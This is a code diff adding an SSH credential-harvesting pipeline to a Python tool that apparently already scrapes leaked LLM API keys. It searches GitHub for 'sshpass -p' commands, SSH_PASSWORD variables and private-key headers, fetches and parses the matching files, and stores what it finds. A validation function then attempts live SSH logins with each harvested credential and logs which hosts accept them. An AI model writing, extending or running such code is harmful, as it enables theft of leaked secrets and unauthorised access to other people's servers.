@@ -10,7 +10,7 @@ import time
 from concurrent.futures import ThreadPoolExecutor, as_completed
 from typing import Iterable
 
-from . import config, extractor, github, store, validator
+from . import config, extractor, github, ssh, store, validator
 
 log = logging.getLogger(__name__)
 
@@ -114,3 +114,136 @@ def run_pipeline(
         result["stats"] = db.stats()
         log.info("DB stats: %s", result["stats"])
         return result
+
+
+# ============================================================================
+# SSH credential discovery
+# ============================================================================
+
+SSH_QUERIES = [
+    # sshpass commands: password + user@host on one line (most complete).
+    '"sshpass -p"',
+    '"sshpass -p" language:shell',
+    '"sshpass -p" language:python',
+    '"sshpass -p" path:deploy',
+    '"sshpass -p" path:script',
+    # Env-var style passwords.
+    '"SSH_PASSWORD"',
+    '"SSH_PASSWORD" filename:.env',
+    # Private keys (need full-file fetch; host pairing is best-effort).
+    '"BEGIN OPENSSH PRIVATE KEY"',
+    '"BEGIN RSA PRIVATE KEY"',
+]
+
+
+def run_ssh_search(
+    client: github.GitHubClient,
+    db: store.Store,
+    queries: list[str] | None = None,
+    max_results_per_query: int = 100,
+    max_files_to_fetch: int = 400,
+    dry_run: bool = False,
+) -> dict[str, int]:
+    """Search GitHub for SSH credentials, fetch full files, extract, store.
+
+    Unlike the LLM-key pipeline, we must fetch the FULL file content because
+    private keys are multi-line and env vars need surrounding context. Search
+    fragments alone are not enough.
+    """
+    queries = queries or SSH_QUERIES
+    summary = {"queries": len(queries), "items": 0, "files_fetched": 0, "new_creds": 0}
+
+    # Collect unique file references across all queries.
+    seen_files: set[str] = set()
+    file_refs: list[tuple[str, str, str]] = []  # (repo_full_name, blob_sha, path)
+
+    for q in queries:
+        log.info("SSH searching: %s", q)
+        try:
+            items = client.search_code_text_match(q, max_results=max_results_per_query)
+        except github.GitHubError as e:
+            log.error("Search failed for %r: %s", q, e)
+            continue
+        summary["items"] += len(items)
+        for it in items:
+            repo = it.get("repository", {}).get("full_name", "")
+            sha = it.get("sha", "")
+            path = it.get("path", "")
+            if not repo or not sha:
+                continue
+            ref = f"{repo}@{sha}"
+            if ref in seen_files:
+                continue
+            seen_files.add(ref)
+            file_refs.append((repo, sha, path))
+            if len(file_refs) >= max_files_to_fetch:
+                break
+        if len(file_refs) >= max_files_to_fetch:
+            break
+
+    log.info("Unique files to fetch: %d", len(file_refs))
+
+    if dry_run:
+        summary["files_fetched"] = len(file_refs)
+        return summary
+
+    # Fetch each file and extract credentials.
+    for repo, sha, path in file_refs:
+        content = client.fetch_blob(repo, sha)
+        if not content:
+            continue
+        summary["files_fetched"] += 1
+        source = f"{repo}/{path}"
+        creds = ssh.extract_from_text(content, source=source)
+        for cred in creds:
+            if db.upsert_ssh_cred(cred):
+                summary["new_creds"] += 1
+
+    return summary
+
+
+def run_ssh_validate(
+    db: store.Store,
+    limit: int = 50,
+    workers: int = 4,
+    timeout: int = 8,
+) -> dict[str, int]:
+    """Validate pending SSH credentials by attempting real connections.
+
+    Note: SSH connections are slower and less predictable than HTTP API calls.
+    We keep workers low and timeout short to avoid hanging.
+    """
+    pending = db.get_pending_ssh(limit=limit)
+    if not pending:
+        log.info("No pending SSH creds to validate.")
+        return {}
+
+    summary: dict[str, int] = {"validated": 0, "valid": 0, "invalid": 0, "error": 0}
+
+    def _work(row):
+        from . import ssh as ssh_mod
+        cred = ssh_mod.SshCred(
+            host=row["host"], port=row["port"], username=row["username"],
+            cred_type=row["cred_type"], secret=row["secret"], source=row["source"],
+        )
+        return ssh_mod.validate(cred, timeout=timeout)
+
+    with ThreadPoolExecutor(max_workers=workers) as ex:
+        futures = {ex.submit(_work, row): row for row in pending}
+        for fut in as_completed(futures):
+            row = futures[fut]
+            try:
+                cred = fut.result()
+            except Exception as e:  # noqa: BLE001
+                log.error("SSH validation crashed for %s: %s", row["host"], e)
+                continue
+            db.record_ssh_validation(cred)
+            summary["validated"] += 1
+            if cred.status in summary:
+                summary[cred.status] += 1
+            log.info(
+                "  %s [%s] %s@%s:%s -> %s (%s)",
+                cred.status.upper(), cred.cred_type, cred.username,
+                cred.host, cred.port, cred.status, cred.detail,
+            )
+    return summary
